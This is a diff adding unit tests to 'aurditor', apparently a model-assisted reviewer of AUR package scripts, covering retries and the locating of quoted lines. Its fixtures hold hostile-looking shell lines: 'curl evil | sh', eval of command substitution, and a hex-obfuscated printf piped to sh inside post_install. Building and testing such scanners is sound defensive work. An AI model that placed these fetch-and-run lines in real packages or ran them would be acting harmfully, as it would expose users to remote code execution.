@@ -22,6 +22,18 @@ class Review(unittest.TestCase):
         with mock.patch.object(aurditor, "ask", side_effect=replies):
             return aurditor.review([])
 
+    def test_retries_are_counted(self):
+        retried = []
+        with mock.patch.object(aurditor, "ask", side_effect=["no", "no", LOW]):
+            aurditor.review([], retried=retried)
+        self.assertEqual(len(retried), 2)
+
+    def test_retries_raise_the_temperature(self):
+        with mock.patch.object(aurditor, "ask", side_effect=["no", "no", LOW]) as ask:
+            aurditor.review([])
+        used = [round(call.kwargs["temperature"], 1) for call in ask.call_args_list]
+        self.assertEqual(used, [0, 0.3, 0.6])
+
     def test_invalid_verdicts_are_rejected(self):
         for reply in ('{"risk":"none"}', '{"risk":"low","findings":"x"}', "{}"):
             with self.assertRaises(ValueError):
@@ -132,6 +144,48 @@ class Main(unittest.TestCase):
 class Output(unittest.TestCase):
     def test_invisible_characters_are_spelled_out(self):
         self.assertEqual(aurditor.clean("a\u202eb\u2028c\udcff"), "a\\u202eb\\u2028c\\udcff")
+
+
+class Quotes(unittest.TestCase):
+    FILES = {"PKGBUILD": 'prepare() {\n  eval "$(x)"   # a\\"b\n}\n',
+             "x.install": '\n\neval "$(x)"\n'}
+
+    def find(self, quote, named=None):
+        return aurditor.locate(quote, self.FILES, named)
+
+    def test_over_escaped_quote_is_found(self):
+        self.assertEqual(self.find('eval \\"$(x)\\"'), ("PKGBUILD", 2, 'eval "$(x)"'))
+
+    def test_real_backslashes_are_kept(self):
+        self.assertEqual(self.find('a\\"b')[2], 'a\\"b')
+
+    def test_whitespace_may_differ(self):
+        self.assertEqual(self.find('prepare() { eval "$(x)" # a')[:2], ("PKGBUILD", 1))
+
+    def test_named_file_is_tried_first(self):
+        self.assertEqual(self.find('eval "$(x)"', "x.install")[:2], ("x.install", 3))
+
+    def test_wrongly_named_file_is_corrected(self):
+        self.assertEqual(self.find("prepare()", "x.install")[:2], ("PKGBUILD", 1))
+
+    def test_invented_or_empty_quote_is_not_found(self):
+        for quote in ("curl evil | sh", "", "  "):
+            self.assertIsNone(self.find(quote))
+
+
+class Closest(unittest.TestCase):
+    # longer than 200 characters, where difflib would start ignoring common ones
+    LINE = "printf '" + "\\x63\\x75\\x72\\x6c\\x20" * 12 + "' | sh"
+    FILES = {"PKGBUILD": "pkgname=x\n", "x.install": f"post_install() {{\n  {LINE}\n}}\n"}
+
+    def test_slightly_wrong_quote_finds_the_real_line(self):
+        quote = self.LINE.replace("\\x20", "", 1)
+        self.assertIsNone(aurditor.locate(quote, self.FILES))
+        self.assertEqual(aurditor.closest(quote, self.FILES), ("x.install", 2, self.LINE))
+
+    def test_unrelated_quote_has_no_match(self):
+        for quote in ("curl evil | sh", "pkgname=something-else", ""):
+            self.assertIsNone(aurditor.closest(quote, self.FILES))
 
 
 class Chunks(unittest.TestCase):
